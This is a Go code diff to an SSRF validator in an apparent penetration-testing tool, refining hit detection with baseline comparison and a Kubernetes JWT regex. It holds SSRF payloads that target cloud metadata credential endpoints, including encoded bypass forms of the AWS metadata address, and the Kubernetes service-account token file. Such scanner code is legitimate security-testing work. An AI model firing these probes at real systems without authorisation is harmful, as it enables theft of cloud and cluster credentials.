@@ -5,11 +5,14 @@ import (
 	"fmt"
 	"net/http"
 	"net/url"
+	"regexp"
 	"strings"
 	"time"
 
 	"github.com/Autumn-27/artex/payload"
 )
+
+var reK8sJWT = regexp.MustCompile(`eyJ[A-Za-z0-9_-]{15,}\.eyJ[A-Za-z0-9_-]{15,}\.[A-Za-z0-9_-]{15,}`)
 
 // SSRFOOB 是外带回连的接入面：工具层用 listener.Manager 实现它（起临时监听、
 // 按超时查会话 Preview 是否含 token），validators 包保持纯函数。
@@ -97,6 +100,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	}
 
 	// 2) 文件读取响应型（SSRF-with-response 最常见形态）
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
 	type respProbe struct {
 		name    string
 		value   string
@@ -114,11 +118,12 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		if isWAFBlockStatus(st) {
 			wafBlocked = true
 		}
-		hit := err == nil && containsAny(body, fp.signals)
+		sigHit := firstDifferentialHit(baseBody, body, fp.value, fp.signals)
+		hit := err == nil && sigHit != ""
 		probes = append(probes, ProbeResult{
 			Name: fp.name, Injected: fp.value, Hit: hit,
 			Detail: verdictText(hit,
-				"响应含读取内容强特征（"+firstHit(body, fp.signals)+"）——SSRF 读文件确认",
+				"响应含读取内容强特征（"+sigHit+"）——SSRF 读文件确认",
 				"响应无文件内容特征",
 			),
 		})
@@ -135,14 +140,14 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		{"meta_aws_dword", "http://2852039166/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
 		{"meta_aws_ipv6", "http://[::ffff:169.254.169.254]/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
 		{"meta_ecs", "http://169.254.170.2/v2/credentials/", []string{"AccessKeyId", "SecretAccessKey", "RoleArn"}},
-		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{"computeMetadata", "instance"}},
-		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{"subscriptionId", `"compute"`}},
+		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{`"projectId"`, `"numericProjectId"`, "service-accounts/"}},
+		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{`"subscriptionId"`, `"vmId"`}},
 		{"meta_alibaba", "http://100.100.100.200/latest/meta-data/", []string{"instance-id", "ram/security-credentials", "owner-account-id"}},
 		{"meta_tencent", "http://metadata.tencentyun.com/latest/meta-data/", []string{"instance-id", "cam/security-credentials"}},
-		{"meta_huawei", "http://169.254.169.254/openstack/latest/meta_data.json", []string{"uuid", "availability_zone", "securitykey"}},
-		{"meta_oracle", "http://169.254.169.254/opc/v2/instance/", []string{"compartmentId", "canonicalRegionName"}},
-		{"meta_digitalocean", "http://169.254.169.254/metadata/v1.json", []string{"droplet_id", "floating_ip"}},
-		{"meta_k8s", "file:///var/run/secrets/kubernetes.io/serviceaccount/token", []string{"eyJ"}},
+		{"meta_huawei", "http://169.254.169.254/openstack/latest/meta_data.json", []string{`"availability_zone"`, `"project_id"`}},
+		{"meta_oracle", "http://169.254.169.254/opc/v2/instance/", []string{`"compartmentId"`, `"canonicalRegionName"`}},
+		{"meta_digitalocean", "http://169.254.169.254/metadata/v1.json", []string{`"droplet_id"`, `"floating_ip"`}},
+		{"meta_k8s", "file:///var/run/secrets/kubernetes.io/serviceaccount/token", nil},
 	}
 	var creds []CloudCredentials
 	for _, mp := range metaProbes {
@@ -159,7 +164,15 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		if isWAFBlockStatus(st) {
 			wafBlocked = true
 		}
-		hit := err == nil && containsAny(body, mp.signals)
+		hit := false
+		if err == nil && !strings.Contains(body, mp.value) {
+			if mp.name == "meta_k8s" {
+				jwtMatch := reK8sJWT.FindString(body)
+				hit = jwtMatch != "" && !strings.Contains(baseBody, jwtMatch)
+			} else {
+				hit = firstDifferentialHit(baseBody, body, mp.value, mp.signals) != ""
+			}
+		}
 		probes = append(probes, ProbeResult{
 			Name: mp.name, Injected: mp.value, Hit: hit,
 			Detail: verdictText(hit,
@@ -183,7 +196,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			if st == http.StatusTooManyRequests {
 				rateLimited = true
 			}
-			hit := err == nil && containsAny(body, []string{"ami-", "instance-id", "iam/security-credentials", "root:x:0:0"})
+			hit := err == nil && firstDifferentialHit(baseBody, body, av, []string{"ami-", "instance-id", "iam/security-credentials", "root:x:0:0"}) != ""
 			probes = append(probes, ProbeResult{
 				Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
 				Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
@@ -228,6 +241,18 @@ func containsAny(body string, signals []string) bool {
 func firstHit(body string, signals []string) string {
 	for _, s := range signals {
 		if s != "" && stringsContains(body, s) {
+			return s
+		}
+	}
+	return ""
+}
+
+func firstDifferentialHit(baseBody, body, injectedURL string, signals []string) string {
+	if injectedURL != "" && strings.Contains(body, injectedURL) {
+		return ""
+	}
+	for _, s := range signals {
+		if s != "" && stringsContains(body, s) && !stringsContains(baseBody, s) {
 			return s
 		}
 	}
